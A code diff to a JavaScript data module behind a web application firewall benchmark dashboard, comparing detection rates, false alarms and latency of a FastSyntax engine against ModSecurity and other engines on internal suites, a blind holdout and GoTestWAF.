-      { stage: 4, state: "skipped", note: "Hard-blocked deterministically before origin." },
+      { stage: 1, state: "passed", note: "Extracted the note leaf cleanly into 1,024-token BPE subwords." },
+      { stage: 2, state: "flagged", note: "SQL micro-lexer and linear-time CRS sensors spot an active boolean breakout ahead of the English suffix." },
+      { stage: 3, state: "blocked", note: "Symmetric DS-GLU-TCN (161-token bidirectional receptive field) isolates the breakout inside a 16-token micro-span; bounded FiLM gain prevents the prose suffix from muting it, and the 200-tree monotonic GBDT clears block_th=0.720 -> 403 Blocked." },
+      { stage: 4, state: "skipped", note: "Already hard-blocked at Stage 3 before reaching origin." },
     ],
   },
 };
 
-export function getBreakdownSections(data, view) {
+export function getBreakdownSections(data, view, compareKey = "modsec_pl1") {
   const sa = data.suites.suite_a;
-  const sb = data.suites.suite_b_blind;
-  const sc = data.suites.suite_c_wcp2026;
-  const sd = data.suites.suite_d_blind;
-  const se = data.suites.suite_e_blind;
+  const sb = data.suites.suite_b;
+  const sc = data.suites.suite_c;
+  const sd = data.suites.suite_d;
+  const se = data.suites.suite_e;
+  const sg = data.suites.holdout_g;
 
   const makeRows = (suiteObj, groupKey, isBenign) => {
-    const keys = Object.keys(suiteObj.modsec_pl1.stats[groupKey].by_subgroup);
+    const keys = Object.keys(suiteObj.fastsyntax_v13_3.stats[groupKey].by_subgroup);
     const rows = keys.map((sub) => {
       const cells = {};
       for (const ek of ENGINE_ORDER) {
         const s = suiteObj[ek].stats[groupKey].by_subgroup[sub];
         cells[ek] = { blocked: s.blocked, total: s.total, pct: pct1(s.blocked, s.total) };
       }
-      const fs = cells.fastsyntax_v12.pct;
-      const ms = cells.modsec_pl1.pct;
-      const advantage = isBenign ? Number((ms - fs).toFixed(1)) : Number((fs - ms).toFixed(1));
-      const rawDelta = Number((fs - ms).toFixed(1));
+      const fs = cells.fastsyntax_v13_3.pct;
+      const cmp = cells[compareKey].pct;
+      const advantage = isBenign ? Number((cmp - fs).toFixed(1)) : Number((fs - cmp).toFixed(1));
+      const rawDelta = Number((fs - cmp).toFixed(1));
       return {
         rawKey: sub,
         label: SUBGROUP_LABELS[sub] || sub,
-        n: cells.fastsyntax_v12.total,
+        n: cells.fastsyntax_v13_3.total,
         isBenign,
         isSummary: false,
         advantage,
@@ -472,8 +620,8 @@ export function getBreakdownSections(data, view) {
     });
     rows.sort((a, b) => {
       if (b.advantage !== a.advantage) return b.advantage - a.advantage;
-      const aFs = a.cells.fastsyntax_v12.pct;
-      const bFs = b.cells.fastsyntax_v12.pct;
+      const aFs = a.cells.fastsyntax_v13_3.pct;
+      const bFs = b.cells.fastsyntax_v13_3.pct;
       if (isBenign ? aFs !== bFs : bFs !== aFs) return isBenign ? aFs - bFs : bFs - aFs;
       return b.n - a.n;
     });
@@ -486,19 +634,132 @@ export function getBreakdownSections(data, view) {
       const s = suiteObj[ek].stats[groupKey];
       cells[ek] = { blocked: s.blocked, total: s.total, pct: pct1(s.blocked, s.total) };
     }
-    const fs = cells.fastsyntax_v12.pct;
-    const ms = cells.modsec_pl1.pct;
+    const fs = cells.fastsyntax_v13_3.pct;
+    const cmp = cells[compareKey].pct;
     return {
       rawKey: "TOTAL",
       label,
-      n: cells.fastsyntax_v12.total,
+      n: cells.fastsyntax_v13_3.total,
       isBenign,
       isSummary: true,
-      advantage: isBenign ? Number((ms - fs).toFixed(1)) : Number((fs - ms).toFixed(1)),
-      rawDelta: Number((fs - ms).toFixed(1)),
+      advantage: isBenign ? Number((cmp - fs).toFixed(1)) : Number((fs - cmp).toFixed(1)),
+      rawDelta: Number((fs - cmp).toFixed(1)),
       cells,
     };
   };
+
+  if (view === "holdout_g" && sg) {
+    const atkRows = makeRows(sg, "base_attack", false);
+    atkRows.push(makeSummary(sg, "base_attack", "Holdout G Attacks Subtotal", false));
+    const benRows = makeRows(sg, "benign", true);
+    benRows.push(makeSummary(sg, "benign", "Holdout G Benign Subtotal", true));
+    return [
+      {
+        title: "BLIND HOLDOUT G ATTACKS CAUGHT (%) · Higher is better →",
+        mobileTitle: "HOLDOUT G ATTACKS (%) · Higher is better →",
+        isBenign: false,
+        domainMax: 100,
+        rows: atkRows,
+      },
+      {
+        title: "FALSE ALARMS ON LONG-DOC & API BENIGN TRAFFIC (%) · ← Lower is better (0% ideal)",
+        mobileTitle: "HOLDOUT G FALSE ALARMS (%) · ← Lower is better",
+        isBenign: true,
+        domainMax: 100,
+        rows: benRows,
+      },
+    ];
+  }
+
+  if (view === "gotestwaf" && data.gotestwaf_grouped) {
+    const grp = data.gotestwaf_grouped;
+    const atkKeys = Object.keys(grp.fastsyntax_v13_3.attacks);
+    const atkRows = atkKeys.map((bk) => {
+      const cells = {};
+      for (const ek of ENGINE_ORDER) {
+        const s = grp[ek].attacks[bk];
+        cells[ek] = { blocked: s.blocked, total: s.total, pct: s.pct };
+      }
+      const fs = cells.fastsyntax_v13_3.pct;
+      const cmp = cells[compareKey].pct;
+      return {
+        rawKey: bk,
+        label: SUBGROUP_LABELS[bk] || bk,
+        n: cells.fastsyntax_v13_3.total,
+        isBenign: false,
+        isSummary: false,
+        advantage: Number((fs - cmp).toFixed(1)),
+        rawDelta: Number((fs - cmp).toFixed(1)),
+        cells,
+      };
+    });
+    atkRows.sort((a, b) => b.advantage - a.advantage || b.n - a.n);
+
+    // Add Plain+URL subtotal and All Attacks subtotal
+    const puCells = {};
+    const allCells = {};
+    for (const ek of ENGINE_ORDER) {
+      const pu = data.gotestwaf_plain_url[ek];
+      puCells[ek] = { blocked: pu.attacks_blocked, total: pu.attacks_total, pct: Number(pu.recall_pct.toFixed(1)) };
+      const sm = data.suites.gotestwaf[ek].summary;
+      allCells[ek] = { blocked: sm.attacks_blocked, total: sm.attacks_total, pct: Number(sm.recall_pct.toFixed(1)) };
+    }
+    atkRows.push({
+      rawKey: "TOTAL_PU",
+      label: "Plain + URL Attacks Subtotal (excl. Base64Flat)",
+      n: puCells.fastsyntax_v13_3.total,
+      isBenign: false,
+      isSummary: true,
+      advantage: Number((puCells.fastsyntax_v13_3.pct - puCells[compareKey].pct).toFixed(1)),
+      rawDelta: Number((puCells.fastsyntax_v13_3.pct - puCells[compareKey].pct).toFixed(1)),
+      cells: puCells,
+    });
+    atkRows.push({
+      rawKey: "TOTAL_ALL",
+      label: "All GoTestWAF Attacks (incl. Base64Flat)",
+      n: allCells.fastsyntax_v13_3.total,
+      isBenign: false,
+      isSummary: true,
+      advantage: Number((allCells.fastsyntax_v13_3.pct - allCells[compareKey].pct).toFixed(1)),
+      rawDelta: Number((allCells.fastsyntax_v13_3.pct - allCells[compareKey].pct).toFixed(1)),
+      cells: allCells,
+    });
+
+    const benCells = {};
+    for (const ek of ENGINE_ORDER) {
+      const s = grp[ek].benign.gtw_benign_false_pos;
+      benCells[ek] = { blocked: s.blocked, total: s.total, pct: s.pct };
+    }
+    const benRows = [
+      {
+        rawKey: "gtw_benign_false_pos",
+        label: SUBGROUP_LABELS.gtw_benign_false_pos,
+        n: benCells.fastsyntax_v13_3.total,
+        isBenign: true,
+        isSummary: false,
+        advantage: Number((benCells[compareKey].pct - benCells.fastsyntax_v13_3.pct).toFixed(1)),
+        rawDelta: Number((benCells.fastsyntax_v13_3.pct - benCells[compareKey].pct).toFixed(1)),
+        cells: benCells,
+      },
+    ];
+
+    return [
+      {
+        title: "EXTERNAL GOTESTWAF ATTACKS CAUGHT (%) · Higher is better →",
+        mobileTitle: "GOTESTWAF ATTACKS (%) · Higher is better →",
+        isBenign: false,
+        domainMax: 100,
+        rows: atkRows,
+      },
+      {
+        title: "GOTESTWAF FALSE-POSITIVE TEXTS (%) · ← Lower is better (0% ideal)",
+        mobileTitle: "GOTESTWAF FALSE ALARMS (%) · ← Lower is better",
+        isBenign: true,
+        domainMax: 40,
+        rows: benRows,
+      },
+    ];
+  }
 
   if (view === "suite_e" && se) {
     const atkRows = makeRows(se, "base_attack", false);
@@ -649,18 +910,22 @@ export function getBreakdownSections(data, view) {
 
 export function getLatencyAndRam(data, profile) {
   const sa = data.suites.suite_a;
-  const fsP50 = sa.fastsyntax_v12.latency[profile].p50_ms;
+  const p50s = ENGINE_ORDER.map((k) => sa[k].latency[profile].p50_ms);
+  const minP50 = Math.min(...p50s);
+
   return ENGINE_ORDER.map((key) => {
     const meta = data.engine_meta[key];
     const lat = sa[key].latency[profile];
     const fp = data.footprint[key];
-    const ratio = lat.p50_ms / Math.max(0.001, fsP50);
-    const speedTag =
-      key === "fastsyntax_v12"
-        ? "FASTEST"
-        : ratio >= 10
-        ? `${Math.round(ratio)}× slower`
-        : `${ratio.toFixed(1)}× slower`;
+    const ratio = lat.p50_ms / Math.max(0.001, minP50);
+    const isFastest = lat.p50_ms <= minP50 + 0.0005;
+    const speedTag = isFastest
+      ? "FASTEST"
+      : ratio <= 1.06
+      ? `${ratio.toFixed(2)}× (tie)`
+      : ratio >= 10
+      ? `${Math.round(ratio)}× slower`
+      : `${ratio.toFixed(1)}× slower`;
     return {
       key,
       short: meta.short,
@@ -669,6 +934,7 @@ export function getLatencyAndRam(data, profile) {
       p95: lat.p95_ms,
       p99: lat.p99_ms,
       rps: lat.rps,
+      isFastest,
       speedTag,
       idleRam: fp.idle_4w.total_mib,
       loadedRam: fp.loaded_4w.total_mib,
@@ -680,194 +946,18 @@ export function getLatencyAndRam(data, profile) {
   });
 }
 
-// =============================================================================
-// FIGURE 7: Zero-Retrain Anti-Distraction Benchmark (15,027 reqs) & Holdout F
-// Exact measured stateless Rust engine results with frozen 114,254 B weights
-// =============================================================================
-export const DECOY_APPROACHES = [
-  {
-    key: "baseline",
-    short: "v12 Baseline (Single 512 B Peak)",
-    mobileShort: "v12 Baseline",
-    tag: "Original",
-    color: "#94a3b8",
-    extraBytes: 0,
-    decoyRecall: 77.2,
-    suiteEPad2k: 61.0,
-    suiteEBalAcc: 92.59,
-    suitesAcFpr: 7.1,
-    benign4kbMs: 10.15,
-    stress16kbMs: 16.16,
-    note: "Single 512 B spotlight snaps onto loud front decoy syntax and skips quiet tail exploits. Uncollapsed regexes thrash the 256 KB lazy-DFA cache.",
-  },
-  {
-    key: "approach2_naive",
-    short: "Approach 2 (Naive): Global Max-Pool",
-    mobileShort: "A2: Global Max",
-    tag: "0 B added",
-    color: "#ef4444",
-    extraBytes: 0,
-    decoyRecall: 57.7,
-    suiteEPad2k: null,
-    suiteEBalAcc: null,
-    suitesAcFpr: null,
-    benign4kbMs: null,
-    stress16kbMs: null,
-    note: "Dropped early during decoy screening: global max-pooling across 2,048 tokens let decoy tokens saturate benign channels trained at 96 tokens, dropping decoy recall to 57.7%.",
-  },
-  {
-    key: "approach1",
-    short: "Approach 1: Collapse + Sliding Windows",
-    mobileShort: "A1: Sliding Win",
-    tag: "0 B added",
-    color: "#f59e0b",
-    extraBytes: 0,
-    decoyRecall: 88.2,
-    suiteEPad2k: 66.0,
-    suiteEBalAcc: 92.71,
-    suitesAcFpr: 7.7,
-    benign4kbMs: 1.64,
-    stress16kbMs: 1.06,
-    note: "Evaluates separate overlapping slices cleanly, yet resets causal left context at every window boundary and pays redundant TCN passes.",
-  },
-  {
-    key: "approach3",
-    short: "Approach 3: Learned Char-Ngram Top-6",
-    mobileShort: "A3: Learned Top-6",
-    tag: "+2.0 KB",
-    color: "#38bdf8",
-    extraBytes: 2048,
-    decoyRecall: 90.2,
-    suiteEPad2k: 68.0,
-    suiteEBalAcc: 92.83,
-    suitesAcFpr: 6.9,
-    benign4kbMs: 1.88,
-    stress16kbMs: 1.02,
-    note: "2,048-bucket linear scorer picks 6 diverse spans and even lowers Suites A-C FPR to 6.9%, yet adds 2 KB of new weights and still slices windows.",
-  },
-  {
-    key: "initial_local_tcn",
-    short: "Approach 2+4: Local-Pool TCN (Initial)",
-    mobileShort: "A2+A4 Local Pool",
-    tag: "0 B added",
-    color: "#2dd4bf",
-    extraBytes: 0,
-    decoyRecall: 92.8,
-    suiteEPad2k: 76.0,
-    suiteEBalAcc: 93.13,
-    suitesAcFpr: 7.6,
-    benign4kbMs: 1.87,
-    stress16kbMs: 1.05,
-    note: "First zero-retrain synthesis: O(N) repetition collapse + single-pass O(T) TCN with 96-token local pooling and Bonferroni damping.",
-  },
-  {
-    key: "winner_local_tcn",
-    short: "Shipped v12: Local-Pool TCN + DFA Fix",
-    mobileShort: "Shipped Hardened",
-    tag: "0 B added",
-    color: "#10b981",
-    extraBytes: 0,
-    decoyRecall: 97.3,
-    suiteEPad2k: 85.0,
-    suiteEBalAcc: 93.5,
-    suitesAcFpr: 7.9,
-    benign4kbMs: 1.07,
-    stress16kbMs: 0.314,
-    note: "Closes the 4 KB and 2,048-token cliffs with head+tail passes, 32-token AST fine pooling, active-window Bonferroni, 2,048-tok request cap, and 4 MB lazy-DFA headroom.",
-  },
-];
-
-export const HOLDOUT_F_RESULTS = {
-  sha256Short: "3ccf3c16...ef2435",
-  totalRequests: 1200,
-  attackBlocked: 650,
-  attackTotal: 700,
-  attackRecallPct: 92.86,
-  benignBlocked: 215,
-  benignTotal: 500,
-  benignFprPct: 43.0,
-  postCapAttackBlocked: 649,
-  postCapAttackRecallPct: 92.71,
-  postCapBenignBlocked: 209,
-  postCapBenignFprPct: 41.8,
-  attacks: [
-    { key: "nonrep_3kb", label: "Non-Repetitive 3 KB Decoy", mobileLabel: "Non-Rep 3 KB Decoy", blocked: 100, total: 100, pct: 100.0, p50Label: "22 µs", p99Label: "16.7 ms" },
-    { key: "nonrep_6kb", label: "Non-Repetitive 6 KB Decoy", mobileLabel: "Non-Rep 6 KB Decoy", blocked: 98, total: 100, pct: 98.0, p50Label: "38 µs", p99Label: "14.2 ms" },
-    { key: "nonrep_mid_4kb", label: "Mid-Field 4 KB Decoy", mobileLabel: "Mid-Field 4 KB", blocked: 98, total: 100, pct: 98.0, p50Label: "30 µs", p99Label: "15.5 ms" },
-    { key: "rep_3kb", label: "Repetitive 3 KB Decoy", mobileLabel: "Repetitive 3 KB", blocked: 92, total: 100, pct: 92.0, p50Label: "25 µs", p99Label: "3.8 ms" },
-    { key: "rep_8kb", label: "Repetitive 8 KB Decoy", mobileLabel: "Repetitive 8 KB", blocked: 90, total: 100, pct: 90.0, p50Label: "57 µs", p99Label: "0.9 ms" },
-    { key: "prose_bonf_3kb", label: "3 KB Plain-Prose Bonferroni Probe", mobileLabel: "Plain-Prose Bonf 3 KB", blocked: 87, total: 100, pct: 87.0, p50Label: "11.9 ms", p99Label: "12.6 ms" },
-    { key: "headdecoy_prose_5kb", label: "5 KB Decoy + Prose + Quiet Tail", mobileLabel: "Decoy + Prose 5 KB", blocked: 85, total: 100, pct: 85.0, p50Label: "3.6 ms", p99Label: "16.5 ms" },
-  ],
-  benign: [
-    {
-      key: "ben_markdown_4kb",
-      label: "4 KB Markdown Technical RFCs",
-      mobileLabel: "Markdown RFCs 4 KB",
-      blocked: 5,
-      total: 100,
-      pct: 5.0,
-      note: "Low false-alarm rate even on long fenced engineering documentation bodies.",
-    },
-    {
-      key: "ben_json_config_4kb",
-      label: "4 KB Multi-Field JSON Configs",
-      mobileLabel: "JSON Configs 4 KB",
-      blocked: 5,
-      total: 100,
-      pct: 5.0,
-      note: "Per-request 2,048-token rollover cap drops this JSON-config genre p99 from 20.5 ms to 16.9 ms.",
-    },
-    {
-      key: "ben_nonrep_16kb_dos",
-      label: "16 KB Unique Prose (DoS Stress)",
-      mobileLabel: "Unique Prose 16 KB",
-      blocked: 25,
-      total: 100,
-      pct: 25.0,
-      note: "Pure-prose body skips TCN cleanly in 745 µs; all 25 FPs came from URL path prior /api/v2/articles (score 0.795, discussed in Limitations).",
-    },
-    {
-      key: "ben_access_logs_6kb",
-      label: "6 KB Raw Shell-Like Server Logs",
-      mobileLabel: "Shell Logs 6 KB",
-      blocked: 80,
-      total: 100,
-      pct: 80.0,
-      note: "Raw log lines resemble shell commands; deploy --syntax-watch-route on log ingestion endpoints.",
-    },
-    {
-      key: "ben_html_email_4kb",
-      label: "4 KB Unescaped HTML in JSON",
-      mobileLabel: "HTML in JSON 4 KB",
-      blocked: 100,
-      total: 100,
-      pct: 100.0,
-      note: "Raw HTML markup inside generic JSON fields triggers XSS sensors; requires route-level watch mode.",
-    },
-  ],
-};
-
-export function getDecoyComparisonRows(metric = "decoyRecall") {
-  return DECOY_APPROACHES.map((a) => ({
-    ...a,
-    value: a[metric],
-  }));
-}
-
 export default {
   ENGINE_ORDER,
+  ALL_ENGINES,
   ENGINE_STYLE,
   SUBGROUP_LABELS,
   WIRE_PAYLOAD_TEXT,
+  CASCADE_MODES,
   PIPELINE_STAGES,
   PIPELINE_SCENARIOS,
-  DECOY_APPROACHES,
-  HOLDOUT_F_RESULTS,
   getOverviewPoints,
   getWireMatrix,
-  simulatePaddingWindow,
+  simulateWindowCascade,
   getBreakdownSections,
   getLatencyAndRam,
-  getDecoyComparisonRows,
 };
